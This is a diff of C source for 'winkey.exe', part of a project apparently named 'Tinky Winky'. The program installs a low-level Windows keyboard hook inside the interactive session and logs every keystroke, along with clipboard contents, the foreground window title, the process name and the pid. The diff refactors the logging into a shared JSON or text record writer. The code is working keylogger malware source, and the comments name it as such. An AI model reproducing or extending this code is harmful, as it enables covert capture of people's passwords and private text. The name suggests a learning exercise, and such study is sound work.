@@ -1,4 +1,4 @@
-﻿/* Tinky Winky - winkey.exe
+/* Tinky Winky - winkey.exe
  *
  * Low level keyboard hook. Runs inside the interactive session (svc.exe makes
  * sure of that) and appends every keystroke to a log together with the
@@ -109,75 +109,51 @@ static void rotate_if_needed(void) {
                       MOVEFILE_REPLACE_EXISTING | MOVEFILE_WRITE_THROUGH);
 }
 
-/* Writes one JSON object per record. Values are written piecewise so even a
- * capped clipboard snapshot cannot overflow a fixed buffer. */
-static void write_json_record(const SYSTEMTIME *when, const wchar_t *type,
-                              const wchar_t *title, const wchar_t *process,
-                              DWORD pid, const wchar_t *text) {
-    wchar_t stamp[64], head[TINKY_PATH];
-
-    json_timestamp(stamp, ARRAYSIZE(stamp), when);
-    (void)StringCchPrintfW(head, ARRAYSIZE(head),
-                           L"{\"ts\":\"%s\",\"type\":\"%s\",\"title\":", stamp, type);
-    (void)append_text(g_cfg.path, head);
-    (void)append_json_string(g_cfg.path, title);
-    (void)append_text(g_cfg.path, L",\"process\":");
-    (void)append_json_string(g_cfg.path, process);
-    (void)StringCchPrintfW(head, ARRAYSIZE(head), L",\"pid\":%lu,\"text\":",
-                           (unsigned long)pid);
-    (void)append_text(g_cfg.path, head);
-    (void)append_json_string(g_cfg.path, text);
-    (void)append_text(g_cfg.path, L"}\r\n");
-}
-
-/* Writes one block: header, keystrokes, newline.
- * This is the only place the keylogger touches the disk.
- */
-static void write_block(const block *item) {
+/* Writes one record: a JSON line, or the locale-formatted text block. */
+static void write_record(const SYSTEMTIME *when, const wchar_t *type,
+                         const wchar_t *title, const wchar_t *process,
+                         DWORD pid, const wchar_t *text) {
     wchar_t header[TINKY_PATH];
     wchar_t date[64], time[64];
 
     rotate_if_needed();
     if (g_cfg.json_output) {
-        write_json_record(&item->when, L"keys", item->title, item->process,
-                          item->pid, item->text);
+        (void)append_json_record(g_cfg.path, when, type, title, process, pid, text);
         return;
     }
+    (void)GetDateFormatEx(LOCALE_NAME_USER_DEFAULT, 0, when, NULL, date, 64, NULL);
+    (void)GetTimeFormatEx(LOCALE_NAME_USER_DEFAULT, 0, when, NULL, time, 64);
 
-    (void)GetDateFormatEx(LOCALE_NAME_USER_DEFAULT, 0, &item->when, NULL, date, 64, NULL);
-    (void)GetTimeFormatEx(LOCALE_NAME_USER_DEFAULT, 0, &item->when, NULL, time, 64);
-
-    if (item->process[0] != L'\0') {
+    if (process[0] != L'\0') {
         (void)StringCchPrintfW(header, TINKY_PATH, L"[%s %s] - '%s' (%s, pid %lu)\r\n",
-                               date, time, item->title, item->process,
-                               (unsigned long)item->pid);
+                               date, time, title, process, (unsigned long)pid);
     } else {
         (void)StringCchPrintfW(header, TINKY_PATH, L"[%s %s] - '%s' (pid %lu)\r\n",
-                               date, time, item->title, (unsigned long)item->pid);
+                               date, time, title, (unsigned long)pid);
     }
-
     (void)append_text(g_cfg.path, header);
-    (void)append_text(g_cfg.path, item->text);
+    if (wcscmp(type, L"clipboard") == 0) {
+        (void)append_text(g_cfg.path, L"[CLIPBOARD]: ");
+    }
+    (void)append_text(g_cfg.path, text);
     (void)append_text(g_cfg.path, L"\r\n");
+}
+
+/* Queued keystroke blocks carry their own context and timestamp. */
+static void write_block(const block *item) {
+    write_record(&item->when, L"keys", item->title, item->process, item->pid,
+                 item->text);
 }
 
 /* Writes a clipboard snapshot with the same foreground context and timestamp
  * header as keyboard blocks. The format is intentionally synchronous: closing
  * and flushing the file makes the text available to readers immediately.
  */
-static void write_clipboard(const wchar_t *text, int chars) {
-    wchar_t header[TINKY_PATH];
-    wchar_t date[64], time[64];
+static void write_clipboard(const wchar_t *text) {
     SYSTEMTIME when;
-    HWND foreground;
-    int        bytes;
-    char      *utf8;
-    HANDLE     file;
-    DWORD      written;
-    static const char prefix[] = "[CLIPBOARD]: ";
-    static const char newline[] = "\r\n";
+    HWND       foreground;
 
-    if (text == NULL || chars <= 0) {
+    if (text == NULL || text[0] == L'\0') {
         return;
     }
     foreground = GetForegroundWindow();
@@ -187,54 +163,7 @@ static void write_clipboard(const wchar_t *text, int chars) {
         return;
     }
     GetLocalTime(&when);
-    rotate_if_needed();
-
-    if (g_cfg.json_output) {
-        wchar_t *copy = (wchar_t *)HeapAlloc(GetProcessHeap(), 0,
-                                             ((SIZE_T)chars + 1) * sizeof(wchar_t));
-        if (copy != NULL) {
-            memcpy(copy, text, (SIZE_T)chars * sizeof(wchar_t));
-            copy[chars] = L'\0';
-            write_json_record(&when, L"clipboard", g_ctx.title, g_ctx.process,
-                              g_ctx.pid, copy);
-            (void)HeapFree(GetProcessHeap(), 0, copy);
-        }
-        return;
-    }
-
-    (void)GetDateFormatEx(LOCALE_NAME_USER_DEFAULT, 0, &when, NULL, date, 64, NULL);
-    (void)GetTimeFormatEx(LOCALE_NAME_USER_DEFAULT, 0, &when, NULL, time, 64);
-
-    if (g_ctx.process[0] != L'\0') {
-        (void)StringCchPrintfW(header, TINKY_PATH, L"[%s %s] - '%s' (%s, pid %lu)\r\n",
-                               date, time, g_ctx.title, g_ctx.process,
-                               (unsigned long)g_ctx.pid);
-    } else {
-        (void)StringCchPrintfW(header, TINKY_PATH, L"[%s %s] - '%s' (pid %lu)\r\n",
-                               date, time, g_ctx.title, (unsigned long)g_ctx.pid);
-    }
-    (void)append_text(g_cfg.path, header);
-
-    bytes = WideCharToMultiByte(CP_UTF8, 0, text, chars, NULL, 0, NULL, NULL);
-    if (bytes <= 0) {
-        return;
-    }
-    utf8 = (char *)HeapAlloc(GetProcessHeap(), 0, (SIZE_T)bytes);
-    if (utf8 == NULL) {
-        return;
-    }
-    (void)WideCharToMultiByte(CP_UTF8, 0, text, chars, utf8, bytes, NULL, NULL);
-    file = CreateFileW(g_cfg.path, FILE_APPEND_DATA,
-                       FILE_SHARE_READ | FILE_SHARE_WRITE,
-                       NULL, OPEN_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
-    if (file != INVALID_HANDLE_VALUE) {
-        (void)WriteFile(file, prefix, (DWORD)(sizeof(prefix) - 1), &written, NULL);
-        (void)WriteFile(file, utf8, (DWORD)bytes, &written, NULL);
-        (void)WriteFile(file, newline, (DWORD)(sizeof(newline) - 1), &written, NULL);
-        (void)FlushFileBuffers(file);
-        (void)CloseHandle(file);
-    }
-    (void)HeapFree(GetProcessHeap(), 0, utf8);
+    write_record(&when, L"clipboard", g_ctx.title, g_ctx.process, g_ctx.pid, text);
 }
 
 /* Queues the in-memory block together with its context. Memory only,
@@ -631,7 +560,16 @@ static void handle_clipboard(HWND window) {
             if (i > CLIPBOARD_MAX_CHARS) {
                 i = CLIPBOARD_MAX_CHARS;
             }
-            write_clipboard(wide, (int)i);
+            if (i > 0) {
+                wchar_t *copy = (wchar_t *)HeapAlloc(
+                    GetProcessHeap(), 0, (i + 1) * sizeof(wchar_t));
+                if (copy != NULL) {
+                    memcpy(copy, wide, i * sizeof(wchar_t));
+                    copy[i] = L'\0';
+                    write_clipboard(copy);
+                    (void)HeapFree(GetProcessHeap(), 0, copy);
+                }
+            }
         }
         (void)GlobalUnlock(handle);
     }
